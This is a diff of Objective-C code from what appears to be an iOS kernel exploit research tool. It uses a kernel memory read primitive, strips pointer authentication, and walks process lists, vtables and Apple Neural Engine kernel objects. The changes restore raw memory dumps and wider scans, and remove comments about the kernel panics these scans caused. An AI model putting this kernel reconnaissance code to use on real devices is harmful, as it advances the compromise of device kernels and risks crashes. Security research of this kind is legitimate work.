@@ -1928,10 +1928,8 @@ typedef struct {
                 continue;
             }
             if (!word) continue;
-            // beta112: the per-word win dump is REMOVED (fully decoded in
-            // revs 14-15: win+0x258 smear slot, +0x1000 bake records,
-            // +0xe10/18 = 2). Reads + target collection stay -- the dump
-            // was ~514 emits of pure format overhead in the bomb zone.
+            [self emit:[NSString stringWithFormat:
+                @"ROUTE-B %@ win +0x%03zx=%@", tag, off, KRWHex64(word)]];
             uint64_t t = RouteBStripPAC(word);
             if (!RouteBPointerPlausible(t)) continue;
             // Skip pointers landing back in the image (window neighbourhood).
@@ -1964,8 +1962,9 @@ typedef struct {
                 uint64_t w = 0;
                 if (![self routeBReadQword:a value:&w]) continue;
                 if (!w) continue;
-                // beta112: raw vtreg emit removed (region decoded in
-                // beta96: fileoff-encoded code ptrs + gMetaClass ref).
+                [self emit:[NSString stringWithFormat:
+                    @"ROUTE-B %@ vtreg +%03zx=%@", tag,
+                    (size_t)(a - vtLo), KRWHex64(w)]];
                 uint64_t s = RouteBStripPAC(w);
                 if (s >= self.slide + 0xfffffe0008468000ULL &&
                     s < self.slide + 0xfffffe000b39c000ULL) {
@@ -2182,12 +2181,19 @@ typedef struct {
                 [self emit:[NSString stringWithFormat:
                     @"ROUTE-B %@ hop-slot[%llu]=%@", tag,
                     (unsigned long long)hslot, KRWHex64(t)]];
-                // beta111: the beta93 raw content dump is REMOVED --
-                // proven exhausted (ARM64 prologues, code pointers) and
-                // the hop-target reads are the freeze zone (chain-011604:
-                // path+worker froze at hop[30]+0x20, kext blraa fault
-                // 0x...0c8c at +23.5 s). The pointer line + the ANE
-                // check stay.
+                // beta93: raw content dump. The targets are INTERIOR
+                // pointers (obj+4), so routeBCheckANEObject's +0/+0x18
+                // reads straddle adjacent qwords and the isa chain never
+                // resolved (beta92: 68 hops, zero name lines).
+                for (int i = 0; i < 8; i += 1) {
+                    uint64_t hw = 0;
+                    [self routeBReadQword:t + (uint64_t)i * 8 value:&hw];
+                    if (hw)
+                        [self emit:[NSString stringWithFormat:
+                            @"ROUTE-B %@ hop[%lu] +%02zx=%@", tag,
+                            (unsigned long)hopDumped, (size_t)i * 8,
+                            KRWHex64(hw)]];
+                }
                 uint64_t hit = [self routeBCheckANEObject:t tag:tag];
                 if (hit && !uc) uc = hit;
             }
@@ -2212,7 +2218,15 @@ typedef struct {
                     @"ROUTE-B %@ hop-val[%lu] rec=%@ val=%@", tag,
                     (unsigned long)hopDumped, KRWHex64(t),
                     KRWHex64(val)]];
-                // beta111: content dump removed (same as above).
+                for (int i = 0; i < 8; i += 1) {
+                    uint64_t hw = 0;
+                    [self routeBReadQword:val + (uint64_t)i * 8 value:&hw];
+                    if (hw)
+                        [self emit:[NSString stringWithFormat:
+                            @"ROUTE-B %@ hop[%lu] +%02zx=%@", tag,
+                            (unsigned long)hopDumped, (size_t)i * 8,
+                            KRWHex64(hw)]];
+                }
                 uint64_t hit = [self routeBCheckANEObject:val tag:tag];
                 if (hit && !uc) uc = hit;
             }
@@ -2423,13 +2437,7 @@ typedef struct {
             }
         }
     }
-    // beta105: MetaClass recon + the 8192-obj DFS never paid (mc always 0,
-    // DFS 1521 visited / zero hits) and both sit in the bomb zone right
-    // before XTASK (chains 224244/230542: last line = MetaClass, then DFS
-    // stalls the carrier -- panic 230448 sbflush family or silent idle).
-    // Same guard disease as the beta103 struct dump: skip when the
-    // container committed; XTASK -> container -> node walk is the value.
-    if (anedProc && !uc && !chaseSlots) {
+    if (anedProc && !uc) {
         // Runtime MetaClass recon: ANEClientHintsUserClient::gMetaClass
         // lives at link 0xb7cc5e8 (symbols.json). Dump the MetaClass it
         // points at to validate the isa->+0x8->class-name convention and
@@ -2480,11 +2488,7 @@ typedef struct {
     // Lightweight: per proc, scan task+0..0x180; for each plausible
     // child read +0/+0x18 and vtreg-check only (~150 reads/proc, ~120 ms
     // total). On a hit, dump + run the heavy dive on that task.
-    // beta111: skip when the container committed -- XTASK has run every
-    // pass since beta99 (268-464 procs, ~20k reads, ~150 ms) with ZERO
-    // hits, and it sits between the window chase and the container
-    // section (the bomb zone). Same guard disease as struct dump/DFS.
-    if (!uc && !chaseSlots) {
+    if (!uc) {
         [self routeBCrumb:[NSString stringWithFormat:
             @"ROUTE-B %@ XTASK: vtable-region scan all procs", tag]];
         entry = [self routeBReadStrip:head + kRouteBProcListOff];
@@ -2568,10 +2572,16 @@ typedef struct {
             uint64_t cobj = chaseContainerObj;
             [self emit:[NSString stringWithFormat:
                 @"ROUTE-B %@ cnode container=%@", tag, KRWHex64(cobj)]];
-            // beta112: the cnode 0x600..0x800 raw dump is REMOVED (record
-            // format decoded: {PAC(slots), counter, PAC(val), heapPtr};
-            // val-chase re-reads what it needs). Saves 64 reads + 64
-            // emits. The 0x668 node-list walk below stays.
+            for (size_t off = 0x600; off <= 0x800; off += 8) {
+                uint64_t w = 0;
+                [self routeBReadQword:cobj + off value:&w];
+                if (w)
+                    [self emit:[NSString stringWithFormat:
+                        @"ROUTE-B %@ cnode +0x%03zx=%@", tag, off,
+                        KRWHex64(w)]];
+            }
+            [self routeBCrumb:[NSString stringWithFormat:
+                @"ROUTE-B %@ cnode dump done", tag]];
             for (size_t off = 0x668; off <= 0x6a8; off += 0x10) {
                 uint64_t n0 = 0, n1 = 0;
                 [self routeBReadQword:cobj + off value:&n0];
@@ -2609,11 +2619,7 @@ typedef struct {
             NSMutableSet<NSNumber *> *valSeen = [NSMutableSet set];
             NSUInteger valDumped = 0;
             for (size_t off = 0x600; off <= 0x800; off += 0x20) {
-                // beta112: cap 20 -> 6. The val band is the device string
-                // heap (chain-225536: ANE RD/WR, ATC1, GFX0/1, dcpext,
-                // iommu-mapper...) -- 6 vals prove the band, 20 was only
-                // bomb exposure.
-                if (valDumped >= 6) break;
+                if (valDumped >= 20) break;
                 uint64_t raw = 0;
                 [self routeBReadQword:cobj + off + 0x10 value:&raw];
                 uint64_t val = RouteBStripPAC(raw);
@@ -2656,14 +2662,6 @@ typedef struct {
                     @"ROUTE-B %@ val[%lu] rec=+0x%03zx val=%@ nz=%lu fl=%lu",
                     tag, (unsigned long)valDumped, off, KRWHex64(val),
                     (unsigned long)valNonzero, (unsigned long)valFailed]];
-                // beta104 back-reference scan (+-0x800 for qwords into
-                // the string) REMOVED in beta110: PROVEN EXHAUSTED -- zero
-                // refs across all 14 vals in chain-225536, and the ~7k
-                // extra reads are exactly the bomb exposure that killed
-                // chains 010424/004716 (path+worker froze mid-val-chase,
-                // physical-aperture fault 0x...0c8c = same site as 222911).
-                // beta103's shape (val-chase = 14x16 reads, DONE in 26 ms
-                // after the window touch) is the one that SURVIVED.
             }
             [self routeBCrumb:[NSString stringWithFormat:
                 @"ROUTE-B %@ val-chase done dumped=%lu", tag,
@@ -2710,21 +2708,14 @@ typedef struct {
     // beta102: mask can be garbage (chain-221521: mask=196612 -> ~196k
     // slot reads of fuse exposure). The probe's real nodes sat <=31;
     // cap the walk at 4096 slots.
-    // beta104: explore slots to 255 when mask is unreliable (chain-225536:
-    // nodes at slots 3..29, everything >31 never explored).
-    uint64_t slotEnd = mask > 31 ? mask : 255;
+    uint64_t slotEnd = mask > 31 ? mask : 31;
     if (slotEnd > 4096) slotEnd = 4096;
     for (uint64_t slot = 0; slot <= slotEnd; slot += 1) {
         uint64_t node = [self routeBReadStrip:slots + slot * 8];
-        // beta106: crumb every 32 slots (the 512-cadence was unreachable
-        // with slotEnd=255, so chains 231237 lost everything between
-        // BAIL-SLOT slot=0 and the end -- the carrier can die without
-        // stalling: DONTWAIT reads just fail and the pass races on).
-        if ((slot & 31) == 31) {
+        if ((slot & 511) == 511) {
             [self routeBCrumb:[NSString stringWithFormat:
-                @"ROUTE-B %@ walk progress slot=%llu nodes=%lu bails=%lu", tag,
-                (unsigned long long)slot, (unsigned long)nodeCount,
-                (unsigned long)nodeBails]];
+                @"ROUTE-B %@ walk progress slot=%llu nodes=%lu", tag,
+                (unsigned long long)slot, (unsigned long)nodeCount]];
         }
         if (!node) continue;
         // beta87 Law-2/4/5 gate (panic 185522: copy_validate 162944 family
@@ -2740,28 +2731,10 @@ typedef struct {
             }
             continue;
         }
-        if (nodeCount < 4) {
-            [self routeBCrumb:[NSString stringWithFormat:
-                @"ROUTE-B %@ node found slot=%llu node=%@", tag,
-                (unsigned long long)slot, KRWHex64(node)]];
-        }
         for (NSUInteger level = 0; level < 2 && node; level += 1) {
             nodeCount += 1;
             uint64_t handle = 0;
             [self routeBReadQword:node + 0x18 value:&handle];
-            // beta104: full node content dump (chain-225536: 12 nodes,
-            // handles are ARM64 code pointers -- we only ever emitted the
-            // handle; dump node+0x00..0x40 for the first 16).
-            if (nodeCount <= 16) {
-                for (size_t j = 0; j < 8; j += 1) {
-                    uint64_t nw = 0;
-                    [self routeBReadQword:node + j * 8 value:&nw];
-                    if (nw)
-                        [self emit:[NSString stringWithFormat:
-                            @"ROUTE-B %@ node[%@] +%02zx=%@", tag,
-                            KRWHex64(node), j * 8, KRWHex64(nw)]];
-                }
-            }
             uint64_t resource = 0;
             NSUInteger resOff = 0;
             for (size_t i = 0; i < sizeof(resourceOffsets) / sizeof(resourceOffsets[0]); i += 1) {
